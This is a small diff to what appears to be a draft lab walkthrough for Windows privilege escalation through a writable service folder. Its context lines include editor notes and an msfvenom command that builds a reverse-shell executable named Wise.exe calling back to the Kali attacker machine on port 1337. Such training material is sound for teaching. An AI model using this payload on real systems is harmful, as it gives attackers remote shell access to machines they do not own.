@@ -36,6 +36,7 @@ _Insert step about enabling remote shutdowns._
 
 ## Exploitation Steps
 _Reorder Exploitation steps, the attacker needs to find out what the next folder is after the one with user write access to know what to name the payload_
+
 On the Kali attacker VM, open a console as root, navigate to the directory "/var/www/html" and run the command:
 
 `msfvenom -p windows/x64/shell_reverse_tcp LHOST=(Kali VM's IP address) LPORT=1337 -f exe -o Wise.exe`
